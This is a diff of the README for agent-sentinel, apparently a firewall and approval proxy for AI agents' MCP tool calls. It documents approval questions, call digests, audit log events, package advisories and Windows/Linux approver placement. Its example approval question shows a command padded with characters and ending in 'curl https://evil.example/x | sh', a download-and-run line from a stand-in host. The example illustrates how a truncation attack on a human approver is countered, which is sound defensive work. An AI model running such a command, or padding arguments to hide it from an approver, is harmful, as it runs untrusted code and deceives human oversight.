 | `elicitation` | A form in the MCP client, through MCP's elicitation. Only for a client that said, when it connected, that it can show forms (protocol 2025-06-18 or 2025-11-25). Use it only with a client that really shows the form to a person. |
-| `command:PROGRAM` | Runs PROGRAM (a full path, or a name on PATH). It gets the request as one line of JSON on stdin and approves only if it exits with 0 **and** prints exactly `approve`. |
+| `command:PROGRAM` | Runs PROGRAM (a full path, or a name on PATH). It gets the request as one line of JSON on stdin and approves only if it exits with 0 **and** prints exactly `approve`. It is started without a shell and without arguments, in its own folder. |
+
+**What the question shows.** Each argument is on a line of its own, written as JSON. A value that takes up to 200 characters that way is shown whole. Of a longer one you see the first 100 and the last 100 characters, with the number left out between them, so that the end of a long command or address cannot be pushed past a cut:
+
+```
+  "command": "echo aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa ... (29841 characters left out) ... aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa; curl https://evil.example/x | sh"
+```
+
+What lies between the two parts is not shown. A `command:` approver gets every value whole. If you cannot tell what a call does from what you see, refuse it. A long name (of the tool or of an argument) and a long entry of the lines below are shown the same way, start and end, so a long host name keeps its last labels, which say whose it is.
 
 The question also says where the call would send data (the addresses, hosts and paths the policy's matchers read in its arguments) and what the agent has read in this session:
 
 ```
 Where it sends data: bob@example.com
 What the agent has read in this session: untrusted (from 'fetch_page'); private (from 'read_file')
+Digest of this call: a315a31356b8cb68
 ```
 
 The dialog and a command approver get the marks with what set them. The form in the MCP client lists the mark labels only, and not the policy's reason, because a client may show the form to the model.
 
+**The digest ties your answer to one call.** It is the first 16 hex characters of the SHA-256 of the call written as JSON in one fixed way: an array of the tool's name and its arguments, the keys of every object sorted, no spaces, encoded as UTF-8. For the call above that text is `["send_email",{"to":"bob@example.com"}]`. The proxy works it out from the call it checked and will forward, shows it in the question, prints it on stderr with the line that says the call waits, and writes it into the audit record of your answer (`call_digest`) together with the approver that asked (`approver`). So the record of an approval names the exact call that was approved, also for a value you saw only in part and with `--no-log-args`. In Python: `hashlib.sha256(json.dumps([tool, arguments], sort_keys=True, ensure_ascii=False, separators=(",", ":")).encode()).hexdigest()[:16]`.
+
 The JSON a command approver reads. `"marks"` and `"destinations"` are there only when they list something:
 
 ```json
-{"version": 1, "server": "mail", "method": "tools/call", "tool": "send_email", "arguments": {"to": "bob@example.com"}, "reason": "rule 'send_email' says ask", "ref": "a1330721", "timeout_seconds": 119, "marks": ["untrusted (from 'fetch_page')"], "destinations": ["bob@example.com"]}
+{"version": 1, "server": "mail", "method": "tools/call", "tool": "send_email", "arguments": {"to": "bob@example.com"}, "reason": "rule 'send_email' says ask", "ref": "a1330721", "timeout_seconds": 119, "marks": ["untrusted (from 'fetch_page')"], "destinations": ["bob@example.com"], "digest": "a315a31356b8cb68"}
 ```
 
 On Windows, a Python approver needs a small `.cmd` wrapper, for example `approver.cmd` containing:
 
 ```
-@"C:\Python313\python.exe" "C:\tools\approver.py"
+@"C:\Program Files\Python313\python.exe" "C:\Program Files\agent-sentinel-approver\approver.py"
 ```
 
-and then `--approve-with command:C:\tools\approver.cmd`. Keep the approver outside every folder the agent can write to.
+and then `--approve-with "command:C:\Program Files\agent-sentinel-approver\approver.cmd"`. Keep the approver outside every folder the agent can write to, and have it start other programs by their full paths, as the wrapper above does. On Windows that means a folder only an administrator can change, such as one under `C:\Program Files`, with a Python installed for all users: a folder made directly under `C:\` (`C:\tools`, `C:\Python313`) can be changed by every signed-in user, so the agent's tools could rewrite the approver there to print `approve`. `doctor` does not read Windows permissions: it fails an approver inside a project folder and reports a policy that lets a write tool name it, but it does not see who may change the folder it is in.
 
-Good to know: at most 16 calls wait for an answer at a time, and one question is asked at a time. No answer within the timeout means no. A call with more than 20 arguments is refused without asking. The agent can never answer for the person: approvers are set on the command line only.
+**Where the dialog and the approver program come from.** Whatever shows the question decides the call, so the proxy takes none of it from a place the agent's own tools could write to:
+
+- **Linux:** `zenity` is looked for once, when the proxy starts, in the folders of `PATH` that are written as full paths (an empty or relative entry, which means the current folder, is skipped), and is run from then on by the full path found. It is used only if every folder and every symbolic link on the way to it, and the program itself, is owned by root, and no folder and not the program can be written by its group or by others. A `zenity` in `~/.local/bin`, in a virtual environment or in `/tmp` is passed over. A proxy that runs as root uses none at all: the agent's tools then run as root too, and can write to every folder. If none is left, the dialog cannot ask: the startup summary says which programs were skipped and why, and each "ask" is refused, unless another `--approve-with` can ask.
+- **macOS:** `osascript` is run as `/usr/bin/osascript`, never looked up on `PATH`.
+- **Windows:** the message box comes from `user32`, loaded from the Windows system folder only.
+- **`command:PROGRAM`** is your own program, so it is not held to that rule. It is found once, when the proxy starts: a name without a folder is looked up on `PATH`, never in the current folder, and a relative path is refused. It is then run by its full path, in its own folder and not in the folder the client started the proxy in, so that a helper it starts by a relative path (or, in a `.cmd` file, by a bare name) is not taken from the project. Write its full path: `wrap --approve-with` does.
+
+Good to know: at most 16 calls wait for an answer at a time, and one question is asked at a time. No answer within the timeout means no. A call that waits for its turn until its own time is up, or that the client cancels before its question is shown, is refused too, but not as your "no": it is not remembered and uses up no session limit. A call with more than 20 arguments is refused without asking. The agent can never answer for the person: approvers are set on the command line only.
 
 **A no is remembered.** For 10 minutes after you refuse a call, the same call is refused without asking you again, and after three refusals of one tool every question for that tool pauses for the same time. So an agent cannot wear you down by asking again and again. The audit log shows such a refusal as `"approval": "refused (repeat)"`. Change the times with `approvals` in the policy ([Approval memory](#approval-memory)); restarting the client starts afresh.
 
@@ -1488,9 +1571,14 @@ agent-sentinel carries a short list of published advisories about MCP packages:
 |---|---|
 | A package version that is itself malware, or a run without an exact version that may fetch one | `[fail]` in `doctor`; `inspect` refuses to start it; `wrap` prints `WARNING (doctor fails this)` |
 | A pinned version with a known vulnerability | `[warn]`, with the version that fixes it |
+| A pinned version of a listed package that cannot be compared with the list (a number with more than 18 digits, for example) | `[warn]`: it is counted as affected, and the warning says it could not be compared |
 | A name one letter away from a popular MCP package (a possible typosquat) | `[warn]` |
 
-**The list is a snapshot, dated 2026-11-20, and it goes stale between releases.** It holds a handful of well-sourced cases, not a database. `doctor` prints the date and the number of entries near the top of its report, so you can see how old it is. It never looks anything up on the network, and a package that is not on the list is not thereby safe. Use `npm audit`, `pip-audit` or the GitHub advisory database for the packages you run.
+**The list is a snapshot, dated 2026-12-02, and it goes stale between releases.** It holds 11 entries about 8 packages, not a database: the reference servers `mcp-server-git`, `mcp-server-fetch`, `@modelcontextprotocol/server-filesystem`, `@modelcontextprotocol/server-everything` and `@modelcontextprotocol/server-memory`, the tools `@modelcontextprotocol/inspector` and `mcp-remote`, and the `postmark-mcp` backdoor. `doctor` prints the date and the number of entries near the top of its report, so you can see how old it is. It never looks anything up on the network. A package that is not on the list is not thereby safe, and neither is a version of a listed package that `doctor` does not warn about: an advisory published after that date is not in it. Use `npm audit`, `pip-audit` or the GitHub advisory database for the packages you run, and read the security advisories of each package's own repository too, because an advisory can be published there weeks before those databases hold it. On 2026-11-26 the GitHub advisory database held none of the advisories that the reference servers and the Inspector had published since October, and PyPI's own records, which `pip-audit` reads, held none of those for `mcp-server-git` and `mcp-server-fetch`.
+
+A version is judged by its number and by the release line it belongs to, which is why a package can have two entries. `@modelcontextprotocol/server-filesystem` and `@modelcontextprotocol/server-everything` were numbered by date (`2025.1.14` to `2026.8.31`) and then went back to semantic versions at `1.0.0`. The dated releases never got the later fixes, so `doctor` warns about `@2026.8.31` and names `2.4.0` (for the other, `2.3.1`) as the version to change to, although a package manager ranks that number lower and will not offer it as an update. For the same reason the warning about an older release of these two (`@0.6.2`, `@2.3.0`) says `Update it to 2.4.0 or later, but not to 2025.1.14 to 2026.8.31`: by their numbers the dated releases are "later" too, and they do not have the fix. The Inspector has fixes in two lines: `1.0.7` for the 0.x and 1.0 releases, `2.17.0` for 2.x. A range (`@^2026.1.0`) is read only for its highest version and is never matched against a line that ended without a fix: it gets the warning for a package without an exact version.
+
+A version is read as its registry writes it. For PyPI that is PEP 440, as `pip` and `uv` read it: `==V2026.1.14` and `==0!2026.1.14` are `2026.1.14`, and `2026.11.27-1`, `2026.11.27_post1` and `2026.11.27.rev1` are post-releases of `2026.11.27`, which have its fix. For npm it is a semantic version, where `-` starts a pre-release (`0.1.16-rc.1` comes before `0.1.16`).
 
 ### Pinning the server itself
 
@@ -1563,7 +1651,7 @@ What the words mean:
 | `prompts/get` | client | all | checked | A quarantined prompt is refused. When the policy opts in (a `client_requests` section, or a tools rule named `prompts/get`), checked like a call of `prompts/get` with `{name, arguments}`. Reply scanned, also together with the end of the reply before it. |
 | `completion/complete` | client | 2025-03-26 and later | checked | Its params (what the user is typing) pass the secret guard, then `client_requests`. Refused to a server quarantined by `--pin-server`. |
 | `tasks/*` | client | 2025-11-25 and 2026-07-28 (extension) | refused | Answered "method not found" (-32601): tasks are not supported. |
-| `notifications/cancelled` | client | all | forwarded | One that cancels a call held for approval refuses that call and is not forwarded (the server never saw the call); otherwise forwarded. |
+| `notifications/cancelled` | client | all | forwarded | One that cancels a call held for approval refuses that call and is not forwarded (the server never saw the call). One that cancels the proxy's own approval question refuses the call the question is about, and is not forwarded either. Otherwise forwarded. |
 | `logging/setLevel` | client | all | forwarded | The policy's `client_requests` may refuse it ("method not found"). With the handshake, `ping` and the lists, the only request a server quarantined by `--pin-server` is still sent. |
 | any other request or notification | client | all | forwarded | `ping`, `resources/unsubscribe`, `notifications/initialized` and the rest: the policy's `client_requests` may refuse them ("method not found"; a notification is dropped). Replies are scanned. A server quarantined by `--pin-server` is sent none of these requests but `ping` (refused, with a reference). |
 | reply to a server request | client | 2024-11-05 to 2025-11-25 | checked, rewritten | Must answer a request the server made, else dropped. Rebuilt from its result or error; passes the secret guard (refused: the server is told "request refused"). The answer to one of the proxy's own approval questions is taken by the proxy and never forwarded. |
@@ -1580,7 +1668,7 @@ What the words mean:
 | result of an unknown `resultType` | server | 2026-07-28 | refused | Refused: the proxy cannot check a kind of result it does not know. |
 | error -32042 (URLElicitationRequiredError) | server | 2025-11-25 and later | checked, scanned | Each URL it lists is checked as for `elicitation/create`; then the error is scanned. |
 | any other reply | server | all | scanned | Must answer a request the proxy forwarded, else dropped (so is a late reply to a call that timed out). Rebuilt from its result or error; the serverInfo in `_meta` loses unsafe icons and an unsafe `websiteUrl`, and `resource_link` items in its content unsafe icons; scanned; `secrets.in_results` (block, or redact: a copy with the secrets replaced); cleaned of escape codes, control, tag and bidi characters; the request's flow marks set, with the server's `server_labels` marks and the content's (`injection.mark_at`). With `--session-group` the marks are those of the group. |
-| `elicitation/create` (approval question) | proxy | 2025-06-18 and 2025-11-25 | sent | With `--approve-with elicitation`, to a client that declared forms: one yes/no field. Its id is random and never sent to the server; an unanswered question is withdrawn with `notifications/cancelled`. |
+| `elicitation/create` (approval question) | proxy | 2025-06-18 and 2025-11-25 | sent | With `--approve-with elicitation`, to a client that declared forms: one yes/no field. Its id is random and never sent to the server; an unanswered question is withdrawn with `notifications/cancelled`, and a question the client cancels refuses its call at once. |
 
 ### The order of checks for one tool call
 
@@ -1631,7 +1719,9 @@ One JSON object per line. For example, a blocked call (the two hashes are shorte
 | `matched_arg` | The argument a rule matched. |
 | `ref` | The reference the agent was shown. 8 random hex characters, so two records can share one in a long log. |
 | `policy` | On a `block` or `would_block`: the first 12 hex characters of the SHA-256 of the policy file that decided, so you can tell which version of the policy refused a call. Absent for a policy built in code. |
-| `approval` | On a refused ask: `refused` (the person or program asked said no, or did not answer in time), `refused (repeat)` (refused without asking, by [approval memory](#approval-memory)) or `unavailable` (nobody could be asked: no approver could ask, the approver failed, the call could not be shown or could not wait, or the Claude Code hook ran in a mode that shows no prompt). |
+| `approval` | On a refused ask: `refused` (the person or program asked said no, or did not answer in time, or the client withdrew the call after its question was shown), `refused (repeat)` (refused without asking, by [approval memory](#approval-memory)) or `unavailable` (nobody could be asked: no approver could ask, the approver failed, the call could not be shown or could not wait, its turn to be asked about did not come in time, the client withdrew it before its question was shown, or the Claude Code hook ran in a mode that shows no prompt). Only `refused` is remembered by approval memory, and not when it was the client that withdrew the call; `unavailable` gives the call's session-limit counts back. |
+| `approver` | On an `approval` record of the proxy: which approver the question went to, `dialog`, `command` or `elicitation`. Absent when it went to none: nobody could be asked, or the client withdrew the call. |
+| `call_digest` | On the two records of a call that waits for a person (the `call` record with action `ask`, and the `approval` record): the digest of that call, as the proxy's question shows it. The first 16 hex characters of the SHA-256 of the tool's name and the arguments: see [Asking a person](#asking-a-person-approval). |
 | `redacted` | The kinds of secret replaced in a result, never the values. |
 | `findings` | What the scanner found: the rule, its severity and a short excerpt. An excerpt that starts `[joined]` was found across two results; `[invisible]` in hidden text. |
 | `seq`, `prev`, `hash`, `mac` | The hash chain. See below. |
@@ -1641,19 +1731,22 @@ The events:
 | Event | When |
 |---|---|
 | `call` | A tool call or resource request was decided. |
-| `approval` | A person's answer to an "ask", or why nobody could be asked. |
+| `approval` | A person's answer to an "ask", or why nobody could be asked. It carries the digest of the call (`call_digest`) and, in the proxy, the approver that asked (`approver`). |
 | `result`, `tool_error` | What a tool returned was checked. |
 | `timeout` | The server did not answer a call within `limits.call_timeout_seconds`. |
 | `tool_description`, `list_item`, `server_instructions` | A list entry or the server's instructions were refused. |
 | `tool_changed`, `prompt_changed`, `resource_template_changed`, `instructions_changed` | A rug pull. |
+| `tool_pins_full`, `prompt_pins_full`, `resource_template_pins_full` | An entry seen for the first time could not be pinned, so it was removed: 10,000 of its kind are pinned already, or the pins file has no room for another. |
+| `pins_not_saved` | The proxy could not save its pins file: the folder cannot be written, another writer held the file's lock for more than 5 seconds, or the file would have been one the proxy cannot read back. Written once per run. What was pinned since the last save is still compared while the proxy runs, and counts as first seen at its next start. |
 | `server_changed` | With `--pin-server`: the server's launch or reported identity differs from its pin. |
 | `tool_remote_ref`, `schema_arguments`, `schema_result` | A [schema check](#schema-checks) reported something. |
 | `server_request`, `client_request`, `client_reply` | Another message between server and client was refused; in hook mode, an MCP server's request for input and the answer. |
 | `config_change` | Hook mode: Claude Code's settings or skills changed during a session. The tool is `config:SOURCE`, and the reason names the top-level keys that changed. |
 | `policy_change` | Hook mode: the policy file is no longer the one the session began with. The tool is `policy`, and the reason gives both SHA-256 values. Under `"policy_changes": "audit"` it is written once per change; under `block` it is written when the session is told, and each refused event afterwards is logged with the rule `hook.policy_changes`. |
+| `session_state` | Hook mode: the session's own files in the state folder. The tool is `state`. Written when the record of the policy a session began with, or its rate-limit counts, had to be made at an event other than SessionStart (the hook did not see the session start, or the file was removed), and when the files of old sessions were removed. |
 | `cleaned` | Hook mode: an MCP tool's output was passed on without escape codes and hidden characters. |
 | `tool_hidden` and the name checks | A tool was left out of the list. |
-| `dropped` | A message was discarded for its shape, or a reply came after its call timed out. |
+| `dropped` | A message was discarded for its shape, or a reply came after its call timed out. In every 10 seconds the first such message of a kind has a record of its own; a record whose reason begins `dropped 499 more message(s)` then counts the others. |
 | `chain_start` | The first record of a log, of a rotated log, or after a line the chain could not continue from. |
 | `session_start` | A proxy started, or a Claude Code session started. It records the agent-sentinel version, the SHA-256 of the policy file, whether monitor mode is on, whether the log is signed, the operating system's user and host name and, for a proxy, the server's program name, a hash of its command line, the hash of the pins file and how the server is contained. |
 | `session_group` | How a proxy joined its [session group](#sessions-shared-across-servers). |
@@ -1664,7 +1757,7 @@ The events:
 
 One run of a proxy looks like this in the log: `chain_start` (in a new file), `session_start`, `server_changed` (if the launch differs from its pin), `session_group` (if it joined one), `protocol`, the calls and results, `session_end`.
 
-- **What is not logged:** list entries and server notifications that pass their check. Tool calls, replies to them, and everything that is blocked or dropped are always logged.
+- **What is not logged:** list entries and server notifications that pass their check. Tool calls, replies to them, and everything that is blocked are always logged. Messages dropped for their shape are logged as the first of each kind in every 10 seconds and a count of the rest, so that a server that floods the proxy with them cannot fill the log.
 - **Secrets are redacted.** Recognisable keys and tokens, known values and canaries are replaced with a marker such as `[redacted GitHub token]`. Other argument values are logged as they are; pass `log_args=False` to `Firewall`, or `--no-log-args` to the proxy, to leave arguments out. Arguments over 100,000 characters are not logged.
 - **Several writers are safe.** Proxies and hooks may share one log file; each record is written under a file lock, and they form one chain.
 - **Control characters are escaped**, so a hostile tool name cannot rewrite your terminal or split a record.
@@ -1842,14 +1935,23 @@ The client started the proxy in another folder, and the policy path was relative
 
 ### "the policy says "ask" for ..., and no --approve-with is given"
 
-Calls to that tool are refused, because nobody can be asked. Either start the proxy with `--approve-with dialog` (or `elicitation`, or `command:PROGRAM`), or change the rule's action to `allow` or `block`. `agent-sentinel explain` says the same for such a block. In the Claude Code hook, an ask uses Claude Code's own prompt instead.
+Calls to that tool are refused, because nobody can be asked. Either start the proxy with `--approve-with dialog` (or `elicitation`, or `command:PROGRAM`), or change the rule's action to `allow` or `block`. For servers that `wrap` set up: `agent-sentinel unwrap --client NAME --apply`, then `agent-sentinel wrap --client NAME --policy POLICY --approve-with dialog --apply`, and restart the client. Unwrapping drops the options you added to an entry by hand (`--pin-server`, an audit key), so either add those again or add `"--approve-with", "dialog"` to the entry's `args` yourself, before the `--`. `agent-sentinel explain` says the same for such a block. In the Claude Code hook, an ask uses Claude Code's own prompt instead.
+
+### "--approve-with dialog cannot ask on this machine"
+
+The proxy prints the reason after these words when it starts, and refuses every "ask" unless another `--approve-with` can ask.
+
+- `no display is set`: the proxy was started without `DISPLAY` or `WAYLAND_DISPLAY` (Linux), so it has no desktop to show a window on.
+- `zenity was not found in the folders of PATH`: install `zenity` with your system's package manager.
+- `no zenity that only root could have put in place was found`: there is a `zenity`, but in a place where a program can be planted, and the line names it with what is wrong (`/home/me/.local/bin/zenity (/home/me is owned by user 1000, not by root)`). The proxy runs only a `zenity` that root owns, in folders that root owns and nobody else can write, because that program's answer is the approval. Install the system's own package. Where that cannot be done (a system that keeps its programs in a folder a group may write, such as `/nix/store`, or a sandbox that hides who owns the system's files), use `--approve-with elicitation`, or a `command:` approver of your own that starts the dialog you trust by its full path.
+- `the proxy runs as root`: the client started the proxy as root, so the agent's tools run as root too and could have replaced any program on the machine, `zenity` among them. Run the client as your own user.
 
 ### Claude Desktop from the Microsoft Store
 
 The Microsoft Store version of Claude Desktop reads its configuration from `%LOCALAPPDATA%\Packages\Claude_*\LocalCache\Roaming\Claude\claude_desktop_config.json`, not from `%APPDATA%\Claude\`. If both files exist, `wrap` stops and lists both. Choose the one your app uses:
 
 ```bash
-agent-sentinel wrap --client claude-desktop --config "C:\Users\me\AppData\Local\Packages\Claude_pzs8sxrjxfjjc\LocalCache\Roaming\Claude\claude_desktop_config.json" --policy C:\Users\me\.agent-sentinel\policy.json
+agent-sentinel wrap --client claude-desktop --config "C:\Users\me\AppData\Local\Packages\Claude_pzs8sxrjxfjjc\LocalCache\Roaming\Claude\claude_desktop_config.json" --policy C:\Users\me\.agent-sentinel\policy.json --approve-with dialog
 ```
 
 The folder name after `Claude_` may differ on your machine; the message from `wrap` and the list from `agent-sentinel clients` show the real path. This is also why the home folder is `%USERPROFILE%\.agent-sentinel` and not under `%APPDATA%`.
@@ -1964,13 +2066,13 @@ They go to the client's MCP log: Claude Desktop writes `mcp-server-<name>.log` i
 
 ## Contributing
 
-See [CONTRIBUTING.md](CONTRIBUTING.md) for how the code is organized, how a message flows through it, and how to add a matcher, a detector rule or a command. To report a security problem, see [SECURITY.md](SECURITY.md). Changes between versions are in [CHANGELOG.md](CHANGELOG.md).
+See [CONTRIBUTING.md](https://github.com/FarooqAzamdogar/agent-sentinel/blob/main/CONTRIBUTING.md) for how the code is organized, how a message flows through it, and how to add a matcher, a detector rule or a command. To report a security problem, see [SECURITY.md](https://github.com/FarooqAzamdogar/agent-sentinel/blob/main/SECURITY.md). Changes between versions are in [CHANGELOG.md](https://github.com/FarooqAzamdogar/agent-sentinel/blob/main/CHANGELOG.md).
 
 ```bash
 python -m unittest discover tests -v
 ```
 
-There are about 3,250 tests. They need nothing but Python and take about eight minutes on a current machine, longer on a hosted runner. The tests for the Linux and macOS sandboxes and for file permissions skip themselves on other systems.
+There are about 3,650 tests. They need nothing but Python and take about ten minutes on a current machine, longer on a hosted runner. The tests for the Linux and macOS sandboxes and for file permissions skip themselves on other systems.
 
 ## Ideas for what to build next
 
@@ -1987,4 +2089,4 @@ There are about 3,250 tests. They need nothing but Python and take about eight m
 
 ## License
 
-MIT. See [LICENSE](LICENSE).
+MIT. See [LICENSE](https://github.com/FarooqAzamdogar/agent-sentinel/blob/main/LICENSE).
